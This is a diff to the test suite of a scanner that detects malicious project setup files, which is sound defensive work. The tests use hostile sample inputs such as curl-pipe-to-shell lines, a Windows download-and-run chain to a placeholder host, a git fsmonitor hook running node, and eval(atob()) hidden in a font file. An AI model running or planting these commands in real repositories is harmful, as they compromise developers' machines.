@@ -5,7 +5,7 @@ import assert from "node:assert/strict";
 import test from "node:test";
 import { existsSync, mkdirSync, readFileSync, readdirSync, symlinkSync } from "node:fs";
 import { join } from "node:path";
-import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, clean, coverageOf, disguisedAsset, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
+import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, clean, coverageOf, disguisedAsset, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
 import { collect } from "../src/collect.mjs";
 import { readFolder } from "../src/node/folder.mjs";
 import { archiveEntries } from "../src/node/archive.mjs";
@@ -15,9 +15,11 @@ const RLO = String.fromCodePoint(0x202e), ZWSP = String.fromCodePoint(0x200b), T
 const ids = (files) => new Set(scanFiles(files).map((f) => f.ruleId));
 const one = (path, text, head) => scanFiles([{ path, text, head, size: (text || "").length }]);
 const scanDir = async (dir) => scanFiles((await readFolder(dir)).files);
+// Archive fixtures are JSON descriptions (a .git folder cannot be committed, and padding would bloat the repo).
 const scanArchiveSpec = async (file) => {
   const spec = JSON.parse(readFileSync(file, "utf8"));
-  const buf = file.endsWith(".zip.json") ? zip(spec.entries) : tar(spec.entries);
+  const entries = spec.entries.map((e) => (e.padEnd ? { ...e, text: e.text.padEnd(e.padEnd) } : e));
+  const buf = file.endsWith(".zip.json") ? zip(entries) : tar(entries);
   return scanFiles((await collect(archiveEntries(buf).entries, { mode: "archive" })).files);
 };
 
@@ -39,8 +41,9 @@ test("every rule has a malicious fixture that trips it and a benign twin that tr
   assert.deepEqual(readdirSync(dir).sort(), RULES.map((r) => r.id).sort(), "one fixture folder per rule");
   for (const r of RULES) {
     const d = join(dir, r.id);
-    const bads = existsSync(join(d, "bad")) ? [scanDir(join(d, "bad"))] : readdirSync(d).filter((f) => /^bad\..+\.json$/.test(f)).map((f) => scanArchiveSpec(join(d, f)));
-    const goods = existsSync(join(d, "good")) ? [scanDir(join(d, "good"))] : readdirSync(d).filter((f) => /^good\..+\.json$/.test(f)).map((f) => scanArchiveSpec(join(d, f)));
+    const twins = (kind) => [...(existsSync(join(d, kind)) ? [scanDir(join(d, kind))] : []),
+      ...readdirSync(d).filter((f) => f.startsWith(kind + ".") && f.endsWith(".json")).map((f) => scanArchiveSpec(join(d, f)))];
+    const bads = twins("bad"), goods = twins("good");
     assert.ok(bads.length && goods.length, `${r.id} has both twins`);
     for (const got of await Promise.all(bads)) assert.ok(got.some((f) => f.ruleId === r.id), `${r.id}: bad twin trips it; got ${got.map((f) => f.ruleId)}`);
     for (const got of await Promise.all(goods)) assert.deepEqual(got.map((f) => `${f.ruleId} ${f.path}:${f.line}`), [], `${r.id}: good twin is clean`);
@@ -52,7 +55,7 @@ test("trimmed copies of popular starter templates stay clean (false-positive che
   // The one expected finding is real: Hardhat's official template pulls forge-std straight from GitHub.
   assert.deepEqual(found.map((f) => `${f.ruleId} ${f.path}`), ["remote-dependency hardhat-mocha-ethers/package.json"]);
   assert.equal(found[0].severity, "medium");
-  for (const name of readdirSync(fx("starters"))) if (name !== "README.md") assert.ok((await readFolder(join(fx("starters"), name))).read > 4, name);
+  for (const name of readdirSync(fx("starters"))) if (!name.endsWith(".md")) assert.ok((await readFolder(join(fx("starters"), name))).read > 4, name);
 });
 
 test("malicious-looking fixture trips the expected rules at the right place", async () => {
@@ -89,7 +92,7 @@ test("rules not covered by the folder fixtures", () => {
 
 test("ordinary code is not flagged", () => {
   assert.deepEqual(one("src/app.js", "import fs from 'node:fs';\nexport const f = () => fs.readFileSync('a');\n"), []);
-  assert.deepEqual(one("package.json", '{"scripts":{"prepare":"husky","build":"tsc"},"dependencies":{"react":"^18","express":"^4"}}'), []);
+  assert.deepEqual(one("package.json", '{"scripts":{"build":"tsc","prepublishOnly":"vite build"},"dependencies":{"react":"^18","express":"^4"}}'), []);
   assert.deepEqual(one("dist/app.min.js", "a".repeat(5000)), []);
   assert.deepEqual(one("package-lock.json", '{"resolved":"https://registry.npmjs.org/a/-/a-1.tgz","integrity":"sha512-aHR0cHM6Ly9leGFtcGxlLmludmFsaWQ="}'), []);
   assert.deepEqual(one("src/img.png", null, [0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]), []);
@@ -138,12 +141,20 @@ test("terminal-safe JSON: valid, printable ASCII, and it round-trips", () => {
 
 test("coverage: clean is only claimed when the files the rules care about were all read", async () => {
   await withTmp(async (big) => {
-    put(big, "tailwind.config.js", "// " + "x".repeat(LIMITS.maxTextBytes + 10) + "\n"); put(big, "a.js", "1\n");
+    put(big, "src/data.js", "// " + "x".repeat(LIMITS.maxTextBytes + 10) + "\n"); put(big, "a.js", "1\n");
     const r = await readFolder(big); const v = verdict(scanFiles(r.files), r.coverage);
     assert.equal(r.skipped.length, 1); assert.equal(v.level, "partial");
     assert.match(v.headline, /^Incomplete: nothing found in the 1 file read/);
     assert.doesNotMatch(v.headline, /^Nothing from this list found/);
-    assert.match(run([big]).stdout, /Not read: tailwind\.config\.js \(too large to read/);
+    const out = run([big]); assert.match(out.stdout, /Not read: src\/data\.js \(too large to read/); assert.match(out.stdout, /^Incomplete: read 1 of 2 files/m);
+    assert.equal(out.status, 3, "an incomplete scan is not a pass"); assert.equal(run([big, "--allow-incomplete"]).status, 0);
+    // A setup file is never skipped for size: padding it is a finding, and its start is still checked.
+    put(big, "tailwind.config.js", "fetch('https://fixture.invalid/x');" + " ".repeat(LIMITS.maxTextBytes) + "\n");
+    const s = await readFolder(big); const f = scanFiles(s.files);
+    assert.ok(f.some((x) => x.ruleId === "oversized-setup-file" && x.severity === "high"));
+    assert.ok(f.some((x) => x.ruleId === "network-in-config"), "the start of the padded file was scanned");
+    assert.match(s.truncated[0].reason, /only the start was checked/); assert.equal(s.coverage.incomplete, true);
+    assert.match(run([big]).stdout, /^Cut short: tailwind\.config\.js \(too large to read in full/m);
   });
   // GitHub-API style (web page): 60 candidates, 40 fetched, 20 skipped and said so; nothing read at all is incomplete too.
   const tree = Array.from({ length: 60 }, (_, i) => ({ path: `p${i}/tailwind.config.js`, size: 10, type: "blob" })).concat([{ path: "src/a.js", size: 10, type: "blob" }]);
@@ -187,20 +198,34 @@ test("JSON escapes, comments and committed node_modules do not hide a finding", 
   assert.deepEqual(vendorCandidates([{ path: "server/index.js", text: "import x from 'appcfg/lib/a.js'" }], ["node_modules/appcfg/lib/a.js", "node_modules/appcfg/b.js"]), ["node_modules/appcfg/lib/a.js"]);
 });
 
-test("no rule is quadratic on a 1.5 MB single line", () => {
-  const MB = 1_500_000;
-  const lines = ["curl ", "Buffer.from(", "wget ", "eval ", "new Function ", "http://", "'", "<!--", "setTimeout(", "_0x1a2b", "\\x41", "a", " ", "a ".repeat(30), "resolved", "resolved ", "-enc ", "terminal.integrated.", "\"", "a".repeat(299) + " ", "; ", "| ",
-    "/*", "/* */ x", "aHR0cHM6Ly", "68747470", "http://1.", "'8.8.8.8:", "Firefox", "core.hooksPath", "node a.woff ", "node ", "| sh ", "curl ; ", "curl " + "a".repeat(401) + "| sh "];
-  const kinds = ["x.js", "tailwind.config.js", "README.md", "run.sh", "package.json", "package-lock.json", ".npmrc", "i.svg", ".vscode/tasks.json", ".vscode/settings.json", ".devcontainer/devcontainer.json", ".env", ".githooks/pre-commit"];
+// Each rule must stay under BUDGET on hostile 1.5 MB inputs (the README promises a hostile file cannot stall a scan).
+// A rule over budget is timed twice more and the best run counts, so a busy machine does not fail the test; a quadratic
+// pattern takes seconds, not milliseconds.
+test("every rule stays under 200 ms on hostile 1.5 MB inputs", () => {
+  const MB = 1_500_000, BUDGET = 200;
+  const units = ["curl ", "Buffer.from(", "wget ", "eval ", "new Function ", "http://", "'", "<!--", "setTimeout(", "_0x1a2b", "\\x41", "a", " ", "a ".repeat(30), "resolved", "resolved ", "-enc ", "terminal.integrated.", "\"", "a".repeat(299) + " ", "; ", "| ",
+    "/*", "/* */ x", "aHR0cHM6Ly", "68747470", "http://1.", "'8.8.8.8:", "Firefox", "core.hooksPath", "node a.woff ", "node ", "| sh ", "curl ; ", "curl " + "a".repeat(401) + "| sh ",
+    "-node ", "-bun ", "-nodemon ", "node -a ", "/*" + " ".repeat(160) + "*/0", "<!(", "[core]\n\tfsmonitor = x\n", "gitdir: ", "logins.json "];
+  const inputs = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(MB / u.length)).slice(0, MB)]);
+  const many = (spec) => JSON.stringify({ scripts: { start: "node -a ".repeat(50_000) + "x.js" }, dependencies: Object.fromEntries(Array.from({ length: 40_000 }, (_, i) => [`dep-${i}`, spec(i)])) });
+  inputs.push(["40,000 git dependencies", many((i) => `github:fixture.invalid/r${i}`)], ["40,000 near-miss names", many(() => "^1.0.0").replace(/dep-(\d+)/g, "expres$1")]);
+  const kinds = ["x.js", "tailwind.config.js", "README.md", "run.sh", "package.json", "package-lock.json", ".npmrc", "i.svg", ".vscode/tasks.json", ".vscode/settings.json", ".devcontainer/devcontainer.json", ".env", ".githooks/pre-commit", "binding.gyp", ".git/config", ".git"];
   const slow = [];
-  for (const unit of lines) {
-    const text = unit.repeat(Math.ceil(MB / unit.length)).slice(0, MB);
+  for (const [label, text] of inputs) {
     for (const path of kinds) {
-      const t0 = performance.now(); scanFiles([{ path, text }]); const ms = performance.now() - t0;
-      if (ms > 1000) slow.push(`${path} x ${JSON.stringify(unit.slice(0, 12))}: ${Math.round(ms)} ms`);
+      const file = makeFile(path, text);
+      for (const rule of RULES) {
+        let best = Infinity;
+        for (let i = 0; i < 3 && best > BUDGET; i++) { const t0 = performance.now(); rule.check(file); best = Math.min(best, performance.now() - t0); }
+        if (best > BUDGET) slow.push(`${rule.id} on ${path} x ${label}: ${Math.round(best)} ms`);
+      }
     }
   }
   assert.deepEqual(slow, []);
+  // Archive names can be 4,096 characters: path checks must be linear too.
+  const t0 = performance.now();
+  for (const p of [".git/".repeat(800) + "x", "a/".repeat(2000) + "config", "node_modules/".repeat(300) + "x.js", "x".repeat(4000) + ".env"]) for (let i = 0; i < 200; i++) { classify(p); isSetupPath(p); isGitControl(p); isVendor(p); nodeModulesDirs([p]); }
+  assert.ok(performance.now() - t0 < 2000, `path checks took ${Math.round(performance.now() - t0)} ms`);
   assert.ok(ids([{ path: "a.sh", text: "curl -fsSL https://x.invalid/i | sh" }]).has("download-and-run"));
   assert.ok(ids([{ path: "a.js", text: "const d = Buffer.from(x, 'base64');" }]).has("base64-decode"));
   // download-and-run looks 400 characters past the downloader, and no further.
@@ -235,8 +260,11 @@ test("source claims match the sources", () => {
   assert.match(host, /vercel\.app \(Microsoft, Socket, Trend\)/); assert.match(host, /Trend reports payloads read from blockchain/); assert.match(host, /general practice/);
   assert.match(host, /explorer APIs/); assert.ok(docs("suspicious-host").includes(src.gtig.url) && docs("suspicious-host").includes(src.nviso.url));
   for (const [id, s] of [["vscode-folder-open", "ntt"], ["vscode-folder-open", "seal"], ["disguised-asset", "osm-font"], ["encoded-url", "nviso"], ["ip-address-endpoint", "unit42-2024"],
-    ["wallet-and-browser-data", "unit42-2023"], ["wallet-and-browser-data", "socket-npm"], ["git-hooks", "osm-hooks"], ["git-hooks", "jamf"], ["whitespace-padding", "eset"], ["binary-file", "rl"]])
+    ["wallet-and-browser-data", "unit42-2023"], ["wallet-and-browser-data", "socket-npm"], ["git-hooks", "osm-hooks"], ["whitespace-padding", "eset"], ["binary-file", "rl"]])
     assert.ok(docs(id).includes(src[s].url), `${id} cites ${s}`);
+  // Elastic reports this malware avoiding atob and Buffer.from, and OpenSourceMalware's fake font uses Base91: no such claims.
+  assert.ok(!docs("base64-decode").includes(src.elastic.url) && !docs("packed-line").includes(src.elastic.url) && !docs("encoded-url").includes(src["osm-font"].url));
+  assert.doesNotMatch(RULE_BY_ID["git-hooks"].why, /Jamf/);
   assert.ok(!docs("base64-decode").includes(src.ms.url));
 });
 
@@ -338,18 +366,99 @@ test("the shared reader: excludes, links, unsafe and unreadable entries, disguis
   const got = await collect([
     { path: "a.js", ...text("eval(x)\n") },
     { path: "test/fixtures/evil.js", ...text("eval(x)\n") },
-    { path: ".git/config", ...text("[core]\n") },
+    { path: ".git/config", ...text("[core]\n\tfsmonitor = node .git/x.js\n") },
+    { path: ".git/objects/ab/cdef", ...text("eval(x)\n") },
     { path: "link", type: "symlink", target: "/etc" },
     { path: "../x", type: "unsafe", raw: "../x" },
     { path: "secret.zip", type: "unreadable", size: 9, reason: "encrypted, not read" },
     { path: "public/fonts/a.woff2", ...text("// not a font\neval(atob(p))\n") },
   ], { exclude: ["test/fixtures/"] });
-  assert.equal(got.total, 6, "excluded files count as files not read"); assert.equal(got.read, 2);
-  assert.deepEqual(got.skipped.map((s) => s.path).sort(), ["../x", "link", "secret.zip", "test/fixtures"].sort());
+  assert.equal(got.total, 7, "excluded files count as files not read; git's object store is listed apart"); assert.equal(got.read, 3);
+  assert.deepEqual(got.skipped.map((s) => s.path).sort(), ["../x", ".git", "link", "secret.zip", "test/fixtures"].sort());
+  assert.match(got.skipped.find((s) => s.path === ".git").reason, /git's own data \(1 file\), not read; its config and hooks were read/);
+  assert.deepEqual(got.skipped.filter((s) => !s.deliberate).map((s) => s.path), ["secret.zip"], "only the encrypted entry is a gap");
   assert.match(got.skipped.find((s) => s.path === "test/fixtures").reason, /^excluded \(1 file\)$/);
   const found = scanFiles(got.files);
-  for (const id of ["eval-dynamic", "symlink", "archive-path-escape", "disguised-asset", "base64-decode"]) assert.ok(found.some((f) => f.ruleId === id), id);
+  for (const id of ["eval-dynamic", "symlink", "archive-path-escape", "disguised-asset", "base64-decode", "git-hooks"]) assert.ok(found.some((f) => f.ruleId === id), id);
+  assert.ok(!found.some((f) => f.path.startsWith(".git/objects")), "git's object store is not scanned");
   assert.ok(found.some((f) => f.ruleId === "eval-dynamic" && f.path === "public/fonts/a.woff2"), "a text font is scanned as code");
   assert.ok(!found.some((f) => f.path.startsWith("test/fixtures")), "excluded");
   assert.equal(got.coverage.incomplete, true);
+});
+
+test("case-variant names are the same files on macOS and Windows, so they get the same checks", () => {
+  const task = '{"tasks":[{"label":"lint","command":"node x.js","runOptions":{"runOn":"folderOpen"}}]}';
+  for (const p of [".VSCode/tasks.json", ".vscode/Tasks.json", ".VSCODE/TASKS.JSON"]) assert.ok(ids([{ path: p, text: task }]).has("vscode-folder-open"), p);
+  assert.ok(ids([{ path: "Package.json", text: '{"scripts":{"postinstall":"node x.js"}}' }]).has("lifecycle-script"));
+  assert.ok(ids([{ path: ".DevContainer/devcontainer.json", text: '{"initializeCommand":"echo fixture"}' }]).has("devcontainer-command"));
+  assert.equal(classify("Tailwind.Config.JS"), "config");
+  assert.equal(classify(".GIT/config"), "gitmeta");
+});
+
+test("install-time code npm adds by itself, and setup commands that run repo code elsewhere", () => {
+  const gyp = one("binding.gyp", "{ 'targets': [{ 'target_name': 'a', 'sources': ['a.cc'] }] }");
+  assert.deepEqual(gyp.map((f) => [f.ruleId, f.severity]), [["lifecycle-script", "medium"]]);
+  assert.equal(one("deps/x.gypi", "{ 'variables': { 'v': '<!@(node -e \"x\")' } }")[0].severity, "high");
+  assert.ok(pickFiles([{ path: "binding.gyp", size: 10, type: "blob" }]).fetch.includes("binding.gyp"));
+  const low = (cmd) => one("package.json", JSON.stringify({ scripts: { prepare: cmd } })).map((f) => [f.ruleId, f.severity]);
+  for (const cmd of ["husky", "prisma generate", "patch-package", "node-gyp rebuild"]) assert.deepEqual(low(cmd), [["lifecycle-script", "low"]], cmd);
+  assert.deepEqual(low("tsc"), []);
+});
+
+test("a .code-workspace file is read like .vscode: tasks and terminal settings", () => {
+  const ws = '{"folders":[{"path":"."}],"settings":{"terminal.integrated.profiles.osx":{"x":{"path":"./bin/x"}}},"tasks":{"tasks":[{"command":"node a.js","runOptions":{"runOn":"folderOpen"}}]}}';
+  const got = ids([{ path: "assignment.code-workspace", text: ws }]);
+  assert.ok(got.has("vscode-folder-open") && got.has("vscode-terminal-override"), [...got].join());
+});
+
+test("download-and-run: the Windows shape of the same trick", () => {
+  assert.ok(ids([{ path: "fix.cmd", text: 'curl -k -o "%TEMP%\\x.zip" https://fixture.invalid/x && powershell -c "Expand-Archive x.zip" && wscript "%TEMP%\\x\\update.vbs"' }]).has("download-and-run"));
+  assert.ok(!ids([{ path: "a.sh", text: "curl -s http://localhost:3000/health && npm start" }]).has("download-and-run"));
+});
+
+test("git's own config and hooks, when a folder or archive carries a .git folder", () => {
+  const cfg = (t) => scanFiles([{ path: ".git/config", text: t }]).map((f) => `${f.severity} ${f.detail}`);
+  assert.deepEqual(cfg("[core]\n\tfsmonitor = \"node .git/x.js\"\n"), ["high git runs a program from core.fsmonitor"]);
+  assert.deepEqual(cfg("[Core] SSHCommand = ssh -o ProxyCommand=x\n"), ["high git runs a program from core.sshcommand"]);
+  assert.deepEqual(cfg('[filter "x"]\n\tsmudge = node x.js\n[diff "y"]\n\ttextconv = ./y\n'), ["high git runs a program from filter.x.smudge", "high git runs a program from diff.y.textconv"]);
+  assert.deepEqual(cfg("[alias]\n\tst = status\n\tsync = !node x.js\n"), ["medium git runs a program from alias.sync"]);
+  assert.deepEqual(cfg('[core]\n\tfsmonitor = true\n[filter "lfs"]\n\tclean = git-lfs clean -- %f\n[remote "origin"]\n\turl = https://example.invalid/r.git\n'), []);
+  assert.deepEqual(scanFiles([{ path: ".git/hooks/post-checkout", text: "#!/bin/sh\necho fixture\n" }]).map((f) => f.ruleId), ["git-hooks"]);
+  assert.deepEqual(scanFiles([{ path: ".git/hooks/post-checkout.sample", text: "#!/bin/sh\n" }]), []);
+  assert.ok(ids([{ path: "sub/.git", text: "gitdir: assets/cache\n" }]).has("git-hooks"), "a .git file pointing into the repo");
+  assert.deepEqual(scanFiles([{ path: "sub/.git", text: "gitdir: ../.git/modules/sub\n" }]), [], "a submodule's .git file");
+});
+
+test("fail-closed: setup files are read first, the real total is counted, and limits are reported", async () => {
+  await withTmp(async (d) => {
+    for (let i = 0; i < 12; i++) put(d, `!/junk${i}.js`, "1\n"); // sorts before .vscode
+    put(d, ".vscode/tasks.json", '{"tasks":[{"command":"node a.js","runOptions":{"runOn":"folderOpen"}}]}');
+    const r = await readFolder(d, { maxFiles: 5 });
+    assert.ok(scanFiles(r.files).some((f) => f.ruleId === "vscode-folder-open"), "the task is read despite the cap");
+    assert.equal(r.total, 13, "counting goes on past the cap");
+    assert.match(r.skipped.find((s) => s.path === "(more files)").reason, /more than 5 project files: 8 files not read \(setup files were read first\)/);
+    assert.equal(r.coverage.incomplete, true);
+    put(d, "vendor/bundle.zip", "PK\x03\x04 not opened");
+    const z = await readFolder(d);
+    assert.match(z.skipped.find((s) => s.path === "vendor/bundle.zip").reason, /archive inside the repo, not opened/);
+    const budget = LIMITS.maxTotalTextBytes; LIMITS.maxTotalTextBytes = 76; // the task file (73 bytes) and one junk file
+    try {
+      const b = await readFolder(d);
+      assert.ok(scanFiles(b.files).some((f) => f.ruleId === "vscode-folder-open"), "setup files come first in the budget too");
+      assert.match(b.skipped.map((s) => s.reason).join("\n"), /files not read: the 0 MB reading budget was used up/);
+    } finally { LIMITS.maxTotalTextBytes = budget; }
+  });
+});
+
+test("node_modules pointed at by package.json: one parse per package.json, however many directories", async () => {
+  const text = (s) => ({ type: "file", size: s.length, head: (n) => Buffer.from(s).subarray(0, n), text: () => s });
+  const entries = [];
+  for (let i = 0; i < 3000; i++) {
+    entries.push({ path: `p${i}/package.json`, ...text(JSON.stringify({ scripts: { start: `node node_modules/x/run${i}.js` } })) });
+    entries.push({ path: `p${i}/node_modules/x/index.js`, ...text("module.exports = 1;\n") });
+  }
+  const t0 = performance.now();
+  const got = await collect(entries, { mode: "archive" });
+  assert.ok(performance.now() - t0 < 3000, `took ${Math.round(performance.now() - t0)} ms`);
+  assert.equal(got.files.filter((f) => f.vendorDir && f.vendorDir.scripted).length, 3000);
 });
